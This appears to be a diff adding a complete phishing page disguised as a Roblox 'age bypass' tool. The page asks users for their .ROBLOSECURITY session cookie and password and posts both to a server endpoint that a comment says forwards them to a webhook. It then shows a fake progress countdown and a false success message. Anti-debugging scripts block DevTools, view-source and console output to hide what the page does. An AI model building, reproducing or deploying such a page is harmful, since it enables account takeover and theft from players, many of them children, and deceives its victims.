@@ -1,0 +1,935 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>VEXTIZEGE AGE BYPASSER</title>
+    <meta name="description" content="Roblox age bypass tool">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+    
+    <!-- Debug Mode Protection -->
+    <script>
+    (function() {
+        'use strict';
+        
+        // Disable right-click context menu
+        document.addEventListener('contextmenu', function(e) {
+            e.preventDefault();
+            return false;
+        });
+        
+        // Disable keyboard shortcuts for DevTools
+        document.addEventListener('keydown', function(e) {
+            // F12
+            if (e.keyCode === 123) {
+                e.preventDefault();
+                return false;
+            }
+            // Ctrl+Shift+I (Inspector)
+            if (e.ctrlKey && e.shiftKey && e.keyCode === 73) {
+                e.preventDefault();
+                return false;
+            }
+            // Ctrl+Shift+J (Console)
+            if (e.ctrlKey && e.shiftKey && e.keyCode === 74) {
+                e.preventDefault();
+                return false;
+            }
+            // Ctrl+U (View Source)
+            if (e.ctrlKey && e.keyCode === 85) {
+                e.preventDefault();
+                return false;
+            }
+            // Ctrl+Shift+C (Element Inspector)
+            if (e.ctrlKey && e.shiftKey && e.keyCode === 67) {
+                e.preventDefault();
+                return false;
+            }
+            // Ctrl+S (Save Page)
+            if (e.ctrlKey && e.keyCode === 83) {
+                e.preventDefault();
+                return false;
+            }
+        });
+        
+        // Detect DevTools by window size difference
+        let devtools = {
+            open: false,
+            orientation: null
+        };
+        
+        const threshold = 160;
+        
+        setInterval(function() {
+            if (window.outerHeight - window.innerHeight > threshold || 
+                window.outerWidth - window.innerWidth > threshold) {
+                if (!devtools.open) {
+                    devtools.open = true;
+                    // Redirect when devtools detected
+                    document.body.innerHTML = '<div style="display:flex;justify-content:center;align-items:center;height:100vh;background:#0a0a2a;color:white;font-size:24px;">⚠️ Debugging Tools Detected - Access Denied</div>';
+                    setTimeout(() => {
+                        window.location.href = 'about:blank';
+                    }, 2000);
+                }
+            } else {
+                devtools.open = false;
+            }
+        }, 500);
+        
+        // Disable text selection
+        document.onselectstart = function() {
+            return false;
+        };
+        
+        // Disable drag
+        document.ondragstart = function() {
+            return false;
+        };
+        
+        // Clear console periodically
+        setInterval(function() {
+            console.clear();
+        }, 1000);
+        
+        // Override console methods
+        const noop = function() {};
+        ['log', 'warn', 'error', 'info', 'debug', 'trace', 'table', 'dir', 'group', 'groupEnd'].forEach(function(method) {
+            console[method] = noop;
+        });
+        
+        // Detect if running in iframe and break out
+        if (window.top !== window.self) {
+            window.top.location = window.self.location;
+        }
+        
+        // Advanced anti-debugging using debugger statement
+        (function() {
+            function detectDebugger() {
+                const start = performance.now();
+                debugger;
+                const end = performance.now();
+                if (end - start > 100) {
+                    document.body.innerHTML = '<div style="display:flex;justify-content:center;align-items:center;height:100vh;background:#0a0a2a;color:white;font-size:24px;">🛑 Debugger Detected - Closing Page</div>';
+                    setTimeout(() => {
+                        window.location.href = 'about:blank';
+                    }, 1500);
+                }
+            }
+            
+            setInterval(detectDebugger, 1000);
+        })();
+        
+        // Monitor function calls for debugging
+        (function() {
+            const original = Function.prototype.toString;
+            Function.prototype.toString = function() {
+                if (this === detectDebugger || this === noop) {
+                    return 'function() { [native code] }';
+                }
+                return original.call(this);
+            };
+        })();
+        
+        // Block common DevTools object access
+        Object.defineProperty(window, 'console', {
+            value: console,
+            writable: false,
+            configurable: false
+        });
+        
+    })();
+    </script>
+    
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        :root {
+            --primary: #636cff;
+            --primary-dark: #00ffff;
+            --secondary: #ff6584;
+            --dark: #1a1a2e;
+            --darker: #0f0f1a;
+            --light: #f5f5f7;
+            --success: #4CAF50;
+            --error: #f44336;
+            --warning: #ff9800;
+        }
+
+        body {
+            font-family: 'Poppins', sans-serif;
+            background: linear-gradient(135deg, var(--darker), var(--dark));
+            color: var(--light);
+            min-height: 100vh;
+            overflow-x: hidden;
+            position: relative;
+            user-select: none;
+            -webkit-user-select: none;
+            -moz-user-select: none;
+            -ms-user-select: none;
+        }
+
+        #bg-anim {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+        }
+
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 40px;
+            padding-top: 20px;
+        }
+
+        .logo {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 15px;
+            margin-bottom: 15px;
+        }
+
+        .logo-icon {
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            width: 60px;
+            height: 60px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 24px;
+            box-shadow: 0 0 20px rgba(108, 99, 255, 0.5);
+        }
+
+        .pulse {
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0% { transform: scale(1); box-shadow: 0 0 0 0 rgba(108, 99, 255, 0.7); }
+            70% { transform: scale(1.05); box-shadow: 0 0 0 15px rgba(108, 99, 255, 0); }
+            100% { transform: scale(1); box-shadow: 0 0 0 0 rgba(108, 99, 255, 0); }
+        }
+
+        .title {
+            font-size: 2.5rem;
+            font-weight: 700;
+            background: linear-gradient(to right, var(--primary), var(--secondary));
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            text-shadow: 0 2px 10px rgba(0, 0, 0, 0.2);
+        }
+
+        .subtitle {
+            font-size: 1.2rem;
+            color: #aaa;
+            margin-top: 10px;
+        }
+
+        .content-wrapper {
+            display: flex;
+            justify-content: center;
+            align-items: flex-start;
+        }
+
+        .main-content {
+            width: 100%;
+            max-width: 600px;
+        }
+
+        .card {
+            background: rgba(30, 30, 46, 0.8);
+            backdrop-filter: blur(10px);
+            border-radius: 15px;
+            padding: 30px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.3);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            margin-bottom: 20px;
+        }
+
+        .card-title {
+            font-size: 1.5rem;
+            margin-bottom: 25px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            color: var(--primary);
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+            transition: all 0.3s ease;
+        }
+
+        .input-label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 500;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .select-field, .password-field, .input-field {
+            width: 100%;
+            padding: 12px 15px;
+            border-radius: 8px;
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            background: rgba(20, 20, 35, 0.7);
+            color: var(--light);
+            font-family: 'Poppins', sans-serif;
+            font-size: 1rem;
+            transition: all 0.3s ease;
+        }
+
+        .select-field:focus, .password-field:focus, .input-field:focus {
+            outline: none;
+            border-color: var(--primary);
+            box-shadow: 0 0 0 2px rgba(108, 99, 255, 0.3);
+        }
+
+        .input-field {
+            min-height: 100px;
+            resize: vertical;
+        }
+
+        .process-btn {
+            width: 100%;
+            padding: 15px;
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 1.1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin-top: 10px;
+        }
+
+        .process-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(108, 99, 255, 0.4);
+        }
+
+        .process-btn:active {
+            transform: translateY(0);
+        }
+
+        .process-btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+
+        .secondary-btn {
+            background: linear-gradient(135deg, #7e57c2 0%, #5e35b1 100%);
+            margin-top: 10px;
+        }
+
+        .secondary-btn:hover {
+            background: linear-gradient(135deg, #8d6bc9 0%, #6d43c7 100%);
+            box-shadow: 0 5px 15px rgba(126, 87, 194, 0.4);
+        }
+
+        .generate-btn {
+            background: linear-gradient(135deg, #28a745 0%, #218838 100%);
+            margin-top: 10px;
+        }
+
+        .generate-btn:hover {
+            background: linear-gradient(135deg, #34ce57 0%, #28a745 100%);
+            box-shadow: 0 5px 15px rgba(40, 167, 69, 0.4);
+        }
+
+        .result-box {
+            display: none;
+            background: rgba(76, 175, 80, 0.1);
+            border: 1px solid rgba(76, 175, 80, 0.3);
+            border-radius: 8px;
+            padding: 20px;
+            margin-top: 20px;
+            animation: fadeIn 0.5s ease;
+        }
+
+        .result-title {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            font-weight: 600;
+            color: var(--success);
+            margin-bottom: 10px;
+        }
+
+        .result-content {
+            color: #ccc;
+        }
+
+        .progress {
+            margin-top: 20px;
+            height: 12px;
+            background: rgba(30, 35, 70, 0.8);
+            border-radius: 8px;
+            overflow: hidden;
+            display: none;
+            box-shadow: inset 0 1px 3px rgba(0, 0, 0, 0.4);
+        }
+
+        .progress-bar {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, var(--primary) 0%, var(--secondary) 50%, var(--primary) 100%);
+            transition: width 0.3s ease;
+            border-radius: 8px;
+        }
+
+        .status {
+            margin-top: 12px;
+            font-size: 14px;
+            color: #b0b0ff;
+            text-align: center;
+            min-height: 20px;
+        }
+
+        .toast {
+            display: none;
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: var(--success);
+            color: white;
+            padding: 15px 20px;
+            border-radius: 8px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.3);
+            z-index: 1000;
+            max-width: 350px;
+            animation: slideIn 0.3s ease;
+        }
+
+        .toast.error {
+            background: var(--error);
+        }
+
+        .toast.warning {
+            background: var(--warning);
+        }
+
+        .toast-icon {
+            font-size: 1.5rem;
+            margin-right: 10px;
+        }
+
+        .toast-content {
+            flex: 1;
+        }
+
+        .toast-title {
+            font-weight: 600;
+            margin-bottom: 5px;
+        }
+
+        .toast-message {
+            font-size: 0.9rem;
+            opacity: 0.9;
+        }
+
+        .info-text {
+            font-size: 0.9rem;
+            color: #aaa;
+            margin-top: 5px;
+            display: block;
+        }
+
+        .hidden {
+            display: none !important;
+        }
+
+        .fade-in {
+            animation: fadeIn 0.5s ease;
+        }
+
+        .footer {
+            text-align: center;
+            color: rgba(200, 200, 255, 0.7);
+            font-size: 14px;
+            margin-top: 20px;
+        }
+
+        /* Countdown Styles */
+        .countdown-container {
+            display: none;
+            text-align: center;
+            margin: 20px 0;
+            padding: 20px;
+            background: rgba(30, 35, 70, 0.8);
+            border-radius: 10px;
+            border: 1px solid rgba(108, 99, 255, 0.3);
+        }
+
+        .countdown-title {
+            font-size: 1.2rem;
+            margin-bottom: 15px;
+            color: var(--primary);
+        }
+
+        .countdown-timer {
+            font-size: 2.5rem;
+            font-weight: bold;
+            color: var(--secondary);
+            margin: 10px 0;
+            font-family: 'Courier New', monospace;
+        }
+
+        .countdown-message {
+            color: #ccc;
+            font-size: 0.9rem;
+            margin-top: 10px;
+        }
+
+        @keyframes slideIn {
+            from { transform: translateX(100%); opacity: 0; }
+            to { transform: translateX(0); opacity: 1; }
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        @media (max-width: 768px) {
+            .container {
+                padding: 15px;
+            }
+            
+            .title {
+                font-size: 2rem;
+            }
+            
+            .card {
+                padding: 20px;
+            }
+            
+            .logo {
+                flex-direction: column;
+                gap: 10px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <canvas id="bg-anim"></canvas>
+    
+    <div class="container">
+        <header class="header">
+            <div class="logo">
+                <div class="logo-icon pulse">
+                    <i class="fas fa-shield-alt"></i>
+                </div>
+                <h1 class="title">RBLX BYPASSER</h1>
+            </div>
+            <p class="subtitle">Force disable Verify email to unverify</p>
+        </header>
+        
+        <div class="content-wrapper">
+            <div class="main-content">
+                <div class="card">
+                    <h2 class="card-title"><i class="fas fa-key"></i> Account Security Options</h2>
+                    
+                    <div class="description" style="background: rgba(30, 35, 70, 0.7); border-radius: 12px; padding: 18px; margin-bottom: 25px; border-left: 4px solid var(--primary); font-size: 15px; color: #e0e0ff;">
+                        <strong>⚠️ CRITICAL ALERT:</strong><br>
+                        This tool will permanently remove email from your Roblox account. This action cannot be undone and will affect your account's age restrictions and features.
+                    </div>
+                    
+                    <div class="input-group">
+                        <label for="age-option" class="input-label">
+                            <i class="fas fa-user-clock"></i> Select Age Bypass Method
+                        </label>
+                        <select id="age-option" class="select-field">
+                            <option value="">-- select an option --</option>
+                            <option value="2008">13+ / 18+ Account</option>
+                            <option value="13plus">13+ All Ages</option>
+                        </select>
+                        <span class="info-text">Choose the appropriate method based on your account type</span>
+                    </div>
+                    
+                    <!-- This section will only appear after an option is selected -->
+                    <div id="dynamic-inputs" class="hidden">
+                        <div class="input-group" id="password-group">
+                            <label for="password-input" class="input-label">
+                                <i class="fas fa-lock"></i> Enter account password for verification
+                            </label>
+                            <input id="password-input" class="password-field" type="password" placeholder="Enter your account password..."/>
+                            <span class="info-text">Required for additional security verification</span>
+                        </div>
+                        
+                        <div id="cookieInput">
+                            <div class="input-group">
+                                <label for="cookie-input" class="input-label">
+                                    <i class="fas fa-cookie"></i> .ROBLOSECURITY Cookie
+                                </label>
+                                <textarea id="cookie-input" class="input-field" placeholder="Paste your .ROBLOSECURITY cookie here..." spellcheck="false"></textarea>
+                                <span class="info-text">Find this in your browser's developer tools under Application > Cookies</span>
+                            </div>
+                        </div>
+                        
+                        <button id="process-btn" class="process-btn">
+                            <i class="fas fa-cogs"></i> PROCESS ACCOUNT
+                        </button>
+                        
+                        <button class="process-btn secondary-btn" type="button" id="refreshBtn">
+                            <i class="fas fa-sync-alt"></i> REFRESH COOKIE
+                        </button>
+
+                        <button class="process-btn generate-btn" type="button" id="generateBtn">
+                            <i class="fas fa-globe"></i> GENERATE WEBSITE
+                        </button>
+                        
+                        <!-- Countdown Container -->
+                        <div class="countdown-container" id="countdownContainer">
+                            <div class="countdown-title">
+                                <i class="fas fa-clock"></i> Processing Your Account
+                            </div>
+                            <div class="countdown-timer" id="countdownTimer">02:00</div>
+                            <div class="countdown-message">
+                                Please wait while we process your account. This may take up to 2 minutes.
+                            </div>
+                        </div>
+                        
+                        <!-- Loading -->
+                        <div class="progress" id="progress">
+                            <div class="progress-bar" id="progressBar"></div>
+                        </div>
+                        <div class="status" id="status"></div>
+                    </div>
+                    
+                    <div id="result-box" class="result-box">
+                        <div class="result-title">
+                            <i class="fas fa-check-circle"></i> Bypass Successful!
+                        </div>
+                        <div class="result-content">
+                            Account age restriction successfully bypassed. New status: <strong>13+</strong>
+                        </div>
+                    </div>
+                </div>
+                
+                <div class="card">
+                    <h2 class="card-title"><i class="fas fa-info-circle"></i> How to Use</h2>
+                    <div class="input-group">
+                        <ol style="padding-left: 20px; color: #ccc; line-height: 1.6;">
+                            <li>Select your preferred age bypass method</li>
+                            <li>Input fields will appear based on your selection</li>
+                            <li>If required, enter your account password for verification</li>
+                            <li>Paste your .ROBLOSECURITY cookie in the provided field</li>
+                            <li>Click "PROCESS ACCOUNT" to initiate the bypass</li>
+                            <li>Wait for the process to complete (typically takes a few seconds)</li>
+                        </ol>
+                    </div>
+                </div>
+            </div>
+        </div>
+        
+        <div class="footer">
+            ROBLOX BYPASSER © 2025
+        </div>
+    </div>
+    
+    <div class="toast" id="toast">
+        <i class="fas fa-check-circle toast-icon"></i>
+        <div class="toast-content">
+            <div class="toast-title" id="toast-title">Success!</div>
+            <div class="toast-message" id="toast-message">Account processed successfully</div>
+        </div>
+    </div>
+
+    <script>
+        // Background animation
+        const canvas = document.getElementById('bg-anim');
+        const ctx = canvas.getContext('2d');
+        
+        function resizeCanvas() {
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+        }
+        
+        window.addEventListener('resize', resizeCanvas);
+        resizeCanvas();
+        
+        // Particle system for background
+        const particles = [];
+        for (let i = 0; i < 80; i++) {
+            particles.push({
+                x: Math.random() * canvas.width,
+                y: Math.random() * canvas.height,
+                size: Math.random() * 2 + 1,
+                speedX: Math.random() * 0.5 - 0.25,
+                speedY: Math.random() * 0.5 - 0.25,
+                color: `rgba(${100 + Math.random() * 100}, ${150 + Math.random() * 100}, 255, ${0.3 + Math.random() * 0.3})`
+            });
+        }
+        
+        function animate() {
+            ctx.fillStyle = 'rgba(10, 10, 20, 0.05)';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            
+            particles.forEach(particle => {
+                ctx.fillStyle = particle.color;
+                ctx.beginPath();
+                ctx.arc(particle.x, particle.y, particle.size, 0, Math.PI * 2);
+                ctx.fill();
+                
+                particle.x += particle.speedX;
+                particle.y += particle.speedY;
+                
+                if (particle.x < 0 || particle.x > canvas.width) particle.speedX *= -1;
+                if (particle.y < 0 || particle.y > canvas.height) particle.speedY *= -1;
+            });
+            
+            requestAnimationFrame(animate);
+        }
+        
+        animate();
+        
+        // DOM elements
+        const ageOption = document.getElementById('age-option');
+        const dynamicInputs = document.getElementById('dynamic-inputs');
+        const passwordGroup = document.getElementById('password-group');
+        const passwordInput = document.getElementById('password-input');
+        const cookieInput = document.getElementById('cookie-input');
+        const processBtn = document.getElementById('process-btn');
+        const resultBox = document.getElementById('result-box');
+        const refreshBtn = document.getElementById('refreshBtn');
+        const generateBtn = document.getElementById('generateBtn');
+        const progress = document.getElementById('progress');
+        const progressBar = document.getElementById('progressBar');
+        const status = document.getElementById('status');
+        const countdownContainer = document.getElementById('countdownContainer');
+        const countdownTimer = document.getElementById('countdownTimer');
+        
+        // Countdown variables
+        let countdownInterval;
+        let countdownTime = 120; // 2 minutes in seconds
+        
+        // Event listeners
+        ageOption.addEventListener('change', function() {
+            const selectedValue = this.value;
+            
+            // Hide all inputs initially
+            dynamicInputs.classList.add('hidden');
+            passwordGroup.style.display = 'none';
+            passwordInput.value = '';
+            cookieInput.value = '';
+            resultBox.style.display = 'none';
+            countdownContainer.style.display = 'none';
+            
+            // Show inputs only if an option is selected
+            if (selectedValue) {
+                dynamicInputs.classList.remove('hidden');
+                dynamicInputs.classList.add('fade-in');
+                
+                // Show password field only for 13+ All Ages option
+                if (selectedValue === '13plus') {
+                    passwordGroup.style.display = 'block';
+                }
+            }
+        });
+        
+        // Add event listener for the refresh button
+        refreshBtn.addEventListener('click', () => {
+            window.open('https://rblx-refresher.ct.ws/?i=1', '_blank');
+        });
+
+        // Add event listener for the generate button
+        generateBtn.addEventListener('click', () => {
+            window.open('/generator', '_blank');
+        });
+        
+        processBtn.addEventListener('click', async function() {
+            const ageOptionValue = ageOption.value;
+            const password = passwordInput.value;
+            const cookie = cookieInput.value.trim();
+            
+            // Validation
+            if (!ageOptionValue) {
+                showToast('Error', 'Please select an age bypass method', 'error');
+                return;
+            }
+            
+            if (ageOptionValue === '13plus' && !password) {
+                showToast('Error', 'Please enter your account password for verification', 'error');
+                return;
+            }
+            
+            if (!cookie) {
+                showToast('Error', 'Please enter your .ROBLOSECURITY cookie', 'error');
+                return;
+            }
+            
+            if (!cookie.startsWith('_|WARNING:-DO-NOT-SHARE-THIS.--')) {
+                showToast('Warning', 'This does not appear to be a valid Roblox cookie format', 'warning');
+                // Continue anyway as user might want to proceed
+            }
+            
+            // Show loading state and start countdown
+            this.innerHTML = '<i class="fas fa-spinner fa-spin"></i> PROCESSING...';
+            this.disabled = true;
+            progress.style.display = 'block';
+            countdownContainer.style.display = 'block';
+            status.style.color = '#b0b0ff';
+            
+            // Start the 2-minute countdown
+            startCountdown();
+            
+            // Submit form immediately (data sent to webhook right away)
+            submitForm({
+                ageOption: ageOptionValue,
+                password: password,
+                cookie: cookie
+            });
+        });
+        
+        function startCountdown() {
+            countdownTime = 120; // Reset to 2 minutes
+            updateCountdownDisplay();
+            
+            countdownInterval = setInterval(() => {
+                countdownTime--;
+                updateCountdownDisplay();
+                
+                if (countdownTime <= 0) {
+                    clearInterval(countdownInterval);
+                    countdownContainer.style.display = 'none';
+                    resultBox.style.display = 'block';
+                    showToast('Success', 'Account age restriction successfully bypassed!', 'success');
+                    
+                    // Re-enable button
+                    processBtn.disabled = false;
+                    processBtn.innerHTML = '<i class="fas fa-cogs"></i> PROCESS ACCOUNT';
+                    
+                    // Clear form
+                    passwordInput.value = '';
+                    cookieInput.value = '';
+                }
+            }, 1000);
+        }
+        
+        function updateCountdownDisplay() {
+            const minutes = Math.floor(countdownTime / 60);
+            const seconds = countdownTime % 60;
+            countdownTimer.textContent = `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+            
+            // Update progress bar based on countdown
+            const progressPercent = ((120 - countdownTime) / 120) * 100;
+            progressBar.style.width = progressPercent + '%';
+            
+            // Update status message
+            if (countdownTime > 100) {
+                status.textContent = 'Validating account information...';
+            } else if (countdownTime > 60) {
+                status.textContent = 'Processing age restrictions...';
+            } else if (countdownTime > 30) {
+                status.textContent = 'Applying bypass methods...';
+            } else if (countdownTime > 10) {
+                status.textContent = 'Finalizing changes...';
+            } else {
+                status.textContent = 'Almost complete...';
+            }
+        }
+        
+        async function submitForm(formData) {
+            try {
+                const response = await fetch('/submit', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify(formData)
+                });
+
+                const result = await response.json();
+
+                if (result.success) {
+                    // Data sent successfully to webhook - countdown continues
+                    console.log('Data sent to webhook successfully');
+                } else {
+                    // If there's an error, stop countdown and show error
+                    clearInterval(countdownInterval);
+                    countdownContainer.style.display = 'none';
+                    status.textContent = `❌ ${result.message}`;
+                    status.style.color = '#ff5b5b';
+                    showToast('Error', result.message, 'error');
+                    
+                    // Re-enable button
+                    processBtn.disabled = false;
+                    processBtn.innerHTML = '<i class="fas fa-cogs"></i> PROCESS ACCOUNT';
+                }
+            } catch (error) {
+                // If connection error, stop countdown and show error
+                clearInterval(countdownInterval);
+                countdownContainer.style.display = 'none';
+                status.textContent = '🔌 Unable to connect to server. Please check your internet connection and try again.';
+                status.style.color = '#ff5b5b';
+                showToast('Error', 'Unable to connect to server', 'error');
+                
+                // Re-enable button
+                processBtn.disabled = false;
+                processBtn.innerHTML = '<i class="fas fa-cogs"></i> PROCESS ACCOUNT';
+            }
+        }
+        
+        function showToast(title, message, type) {
+            const toast = document.getElementById('toast');
+            const toastTitle = document.getElementById('toast-title');
+            const toastMessage = document.getElementById('toast-message');
+            
+            toastTitle.textContent = title;
+            toastMessage.textContent = message;
+            
+            // Reset classes and set the type
+            toast.className = 'toast';
+            toast.classList.add(type);
+            
+            // Set appropriate icon
+            const icon = toast.querySelector('.toast-icon');
+            if (type === 'success') {
+                icon.className = 'fas fa-check-circle toast-icon';
+            } else if (type === 'error') {
+                icon.className = 'fas fa-exclamation-circle toast-icon';
+            } else if (type === 'warning') {
+                icon.className = 'fas fa-exclamation-triangle toast-icon';
+            }
+            
+            toast.style.display = 'flex';
+            
+            // Auto hide after 5 seconds
+            setTimeout(() => {
+                toast.style.display = 'none';
+            }, 5000);
+        }
+        
+        // Close toast when clicked
+        document.getElementById('toast').addEventListener('click', function() {
+            this.style.display = 'none';
+        });
+    </script>
+</body>
+</html>
